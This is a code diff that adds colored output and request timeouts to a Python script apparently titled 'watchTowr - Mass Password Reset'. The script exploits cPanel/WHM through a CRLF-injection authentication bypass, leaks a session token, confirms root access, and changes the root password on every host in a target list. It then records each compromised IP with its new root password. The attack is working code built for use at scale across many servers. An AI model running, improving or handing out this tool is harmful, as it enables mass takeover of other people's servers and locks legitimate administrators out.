@@ -10,6 +10,10 @@ import requests
 import urllib3
 import time
 from datetime import datetime
+from colorama import Fore, Style, init
+
+# Initialize colorama for Windows compatibility
+init(autoreset=True)
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -56,24 +60,29 @@ def http(s, method, scheme, host, port, canonical, path, **kw):
         **kw,
     )
 
-def exploit_and_reset(target_url, new_password):
+def exploit_and_reset(target_url, new_password, timeout=15):
     """Exploit single target and reset password, return (success, ip, password, error)"""
-    print(f"\n[*] Processing: {target_url}")
+    print(f"\n{Fore.CYAN}[*]{Style.RESET_ALL} Processing: {Fore.YELLOW}{target_url}{Style.RESET_ALL}")
     
     scheme, host, port = parse_target(target_url)
     canonical = discover_canonical_host(scheme, host, port)
     if not canonical:
-        print(f"[-] Failed to discover hostname")
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Failed to discover hostname")
         return False, None, None, "Host discovery failed"
     
     s = make_session()
     
     # Stage 1 - Preauth
-    print("[1] minting a preauth session...")
-    r = http(s, "POST", scheme, host, port, canonical,
-             "/login/?login_only=1",
-             data={"user": "root", "pass": "wrong"})
-    
+    print(f"{Fore.CYAN}[1]{Style.RESET_ALL} minting a preauth session...")
+    try:
+        r = http(s, "POST", scheme, host, port, canonical,
+                 "/login/?login_only=1",
+                 data={"user": "root", "pass": "wrong"},
+                 timeout=timeout)
+    except requests.exceptions.RequestException as e:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Connection failed during stage 1: {str(e)[:100]}")
+        return False, host, None, f"Stage 1 failed: {str(e)[:50]}"
+
     cookie_value = None
     for k, v in r.raw.headers.items():
         if k.lower() == "set-cookie" and v.startswith("whostmgrsession="):
@@ -88,55 +97,79 @@ def exploit_and_reset(target_url, new_password):
         session_base = cookie_value.split(",", 1)[0]
     else:
         session_base = cookie_value
-    print(f"    session base = {session_base[:30]}...")
+    print(f"    {Fore.GREEN}session base{Style.RESET_ALL} = {Fore.WHITE}{session_base[:30]}...{Style.RESET_ALL}")
     
     # Stage 2 - CRLF injection
-    print("[2] sending the CRLF injection...")
+    print(f"{Fore.CYAN}[2]{Style.RESET_ALL} sending the CRLF injection...")
     cookie_enc = urllib.parse.quote(session_base)
-    r = http(s, "GET", scheme, host, port, canonical, "/",
-             headers={
-                 "Authorization": f"Basic {PAYLOAD_B64}",
-                 "Cookie": f"whostmgrsession={cookie_enc}",
-             })
-    
+    try:
+        r = http(s, "GET", scheme, host, port, canonical, "/",
+                 headers={
+                     "Authorization": f"Basic {PAYLOAD_B64}",
+                     "Cookie": f"whostmgrsession={cookie_enc}",
+                 },
+                 timeout=timeout)
+    except requests.exceptions.RequestException as e:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Connection failed during stage 2: {str(e)[:100]}")
+        return False, host, None, f"Stage 2 failed: {str(e)[:50]}"
+
     loc = r.headers.get("Location", "")
     m = re.search(r"/cpsess\d{10}", loc)
     if not m:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} No token leaked from redirect")
         return False, host, None, "No token leaked"
     token = m.group(0)
-    print(f"    token = {token}")
+    print(f"    {Fore.GREEN}token{Style.RESET_ALL} = {Fore.WHITE}{token}{Style.RESET_ALL}")
     
     # Stage 3 - Propagate
-    print("[3] firing do_token_denied...")
+    print(f"{Fore.CYAN}[3]{Style.RESET_ALL} firing do_token_denied...")
     cookie_enc = urllib.parse.quote(session_base)
-    r = http(s, "GET", scheme, host, port, canonical, "/scripts2/listaccts",
-             headers={"Cookie": f"whostmgrsession={cookie_enc}"})
-    print(f"    HTTP {r.status_code}")
+    try:
+        r = http(s, "GET", scheme, host, port, canonical, "/scripts2/listaccts",
+                 headers={"Cookie": f"whostmgrsession={cookie_enc}"},
+                 timeout=timeout)
+    except requests.exceptions.RequestException as e:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Connection failed during stage 3: {str(e)[:100]}")
+        return False, host, None, f"Stage 3 failed: {str(e)[:50]}"
+
+    print(f"    HTTP {Fore.YELLOW}{r.status_code}{Style.RESET_ALL}")
     
     # Stage 4 - Verify
-    print("[4] verifying WHM root...")
+    print(f"{Fore.CYAN}[4]{Style.RESET_ALL} verifying WHM root...")
     cookie_enc = urllib.parse.quote(session_base)
-    r = http(s, "GET", scheme, host, port, canonical,
-             f"{token}/json-api/version",
-             headers={"Cookie": f"whostmgrsession={cookie_enc}"})
-    
+    try:
+        r = http(s, "GET", scheme, host, port, canonical,
+                 f"{token}/json-api/version",
+                 headers={"Cookie": f"whostmgrsession={cookie_enc}"},
+                 timeout=timeout)
+    except requests.exceptions.RequestException as e:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Connection failed during stage 4: {str(e)[:100]}")
+        return False, host, None, f"Stage 4 failed: {str(e)[:50]}"
+
     if r.status_code != 200 and '"version"' not in r.text:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Auth bypass failed")
         return False, host, None, "Auth bypass failed"
     
-    print("[+] Auth bypass successful!")
+    print(f"{Fore.GREEN}[+]{Style.RESET_ALL} Auth bypass successful!")
     
     # Reset password
-    print(f"[*] Changing root password to: {new_password}")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} Changing root password to: {Fore.YELLOW}{new_password}{Style.RESET_ALL}")
     cookie_enc = urllib.parse.quote(session_base)
     qs = f"api.version=1&user=root&password={urllib.parse.quote(new_password)}"
     path = f"{token}/json-api/passwd?{qs}"
-    r = http(s, "GET", scheme, host, port, canonical, path,
-             headers={"Cookie": f"whostmgrsession={cookie_enc}"})
-    
+    try:
+        r = http(s, "GET", scheme, host, port, canonical, path,
+                 headers={"Cookie": f"whostmgrsession={cookie_enc}"},
+                 timeout=timeout)
+    except requests.exceptions.RequestException as e:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Connection failed during password reset: {str(e)[:100]}")
+        return False, host, None, f"Password reset failed: {str(e)[:50]}"
+
     if r.status_code == 200:
-        print(f"[+] SUCCESS! Password changed to: {new_password}")
+        print(f"{Fore.GREEN}[+]{Style.RESET_ALL} {Fore.GREEN}SUCCESS!{Style.RESET_ALL} Password changed to: {Fore.YELLOW}{new_password}{Style.RESET_ALL}")
         return True, host, new_password, None
     else:
+        print(f"{Fore.RED}[-]{Style.RESET_ALL} Password reset failed with HTTP {r.status_code}")
         return False, host, None, f"HTTP {r.status_code}"
 
 def save_results(success_list, output_file):
@@ -148,7 +181,7 @@ def save_results(success_list, output_file):
         f.write("#" + "="*50 + "\n\n")
         for item in success_list:
             f.write(f"{item['ip']}|root|{item['password']}\n")
-    print(f"\n[+] Results saved to {output_file} ({len(success_list)} entries)")
+    print(f"\n{Fore.GREEN}[+]{Style.RESET_ALL} Results saved to {Fore.CYAN}{output_file}{Style.RESET_ALL} ({Fore.CYAN}{len(success_list)}{Style.RESET_ALL} entries)")
 
 def main():
     parser = argparse.ArgumentParser(description='watchTowr - Mass Password Reset + Save Results')
@@ -156,6 +189,7 @@ def main():
     parser.add_argument("--list", help="File with list of targets")
     parser.add_argument("--password", required=True, help="New root password")
     parser.add_argument("--delay", type=int, default=2, help="Delay between targets (seconds)")
+    parser.add_argument("--timeout", type=int, default=15, help="Request timeout in seconds")
     parser.add_argument("--output", default="reset_success.txt", help="Output file for successful resets")
     
     args = parser.parse_args()
@@ -167,23 +201,24 @@ def main():
         with open(args.list, 'r') as f:
             targets = [line.strip() for line in f if line.strip()]
     else:
-        print("[!] Please specify --target or --list")
+        print(f"{Fore.RED}[!]{Style.RESET_ALL} Please specify --target or --list")
         sys.exit(1)
     
-    print(f"\n[*] Total targets: {len(targets)}")
-    print(f"[*] New password: {args.password}")
-    print(f"[*] Delay: {args.delay}s")
-    print(f"[*] Output file: {args.output}\n")
+    print(f"\n{Fore.CYAN}[*]{Style.RESET_ALL} Total targets: {Fore.CYAN}{len(targets)}{Style.RESET_ALL}")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} New password: {Fore.YELLOW}{args.password}{Style.RESET_ALL}")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} Delay: {Fore.CYAN}{args.delay}{Style.RESET_ALL}s")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} Timeout: {Fore.CYAN}{args.timeout}{Style.RESET_ALL}s")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} Output file: {Fore.CYAN}{args.output}{Style.RESET_ALL}\n")
     
     success_list = []
     failed_list = []
     
     for i, target in enumerate(targets, 1):
-        print(f"\n{'='*60}")
-        print(f"[{i}/{len(targets)}] {target}")
-        print('='*60)
+        print(f"\n{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
+        print(f"{Fore.WHITE}[{i}/{len(targets)}]{Style.RESET_ALL} {Fore.CYAN}{target}{Style.RESET_ALL}")
+        print(f"{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
         
-        success, ip, pwd, error = exploit_and_reset(target, args.password)
+        success, ip, pwd, error = exploit_and_reset(target, args.password, timeout=args.timeout)
         
         if success:
             success_list.append({
@@ -191,10 +226,10 @@ def main():
                 "password": pwd,
                 "target": target
             })
-            print(f"[+] SUCCESS: {ip}")
+            print(f"{Fore.GREEN}[+] SUCCESS: {ip}{Style.RESET_ALL}")
         else:
             failed_list.append({"target": target, "error": error})
-            print(f"[-] FAILED: {target} - {error}")
+            print(f"{Fore.RED}[-]{Style.RESET_ALL} {Fore.RED}FAILED:{Style.RESET_ALL} {target} - {error}")
         
         time.sleep(args.delay)
     
@@ -203,20 +238,20 @@ def main():
         save_results(success_list, args.output)
     
     # Summary
-    print(f"\n{'='*60}")
-    print(f"SUMMARY")
-    print(f"{'='*60}")
-    print(f"[+] SUCCESS: {len(success_list)}")
-    print(f"[-] FAILED: {len(failed_list)}")
-    print(f"[*] Results saved to: {args.output}")
+    print(f"\n{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
+    print(f"{Fore.WHITE}SUMMARY{Style.RESET_ALL}")
+    print(f"{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
+    print(f"{Fore.GREEN}[+] SUCCESS: {len(success_list)}{Style.RESET_ALL}")
+    print(f"{Fore.RED}[-] FAILED: {len(failed_list)}{Style.RESET_ALL}")
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} Results saved to: {Fore.CYAN}{args.output}{Style.RESET_ALL}")
     
     # Print success list
     if success_list:
-        print(f"\n{'='*60}")
-        print("SUCCESSFUL RESETS (IP|USER|PASSWORD)")
-        print('='*60)
+        print(f"\n{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
+        print(f"{Fore.WHITE}SUCCESSFUL RESETS (IP|USER|PASSWORD){Style.RESET_ALL}")
+        print(f"{Fore.MAGENTA}{'='*60}{Style.RESET_ALL}")
         for item in success_list:
-            print(f"{item['ip']}|root|{item['password']}")
+            print(f"{Fore.GREEN}{item['ip']}{Style.RESET_ALL}|root|{Fore.YELLOW}{item['password']}{Style.RESET_ALL}")
 
 if __name__ == "__main__":
     main()
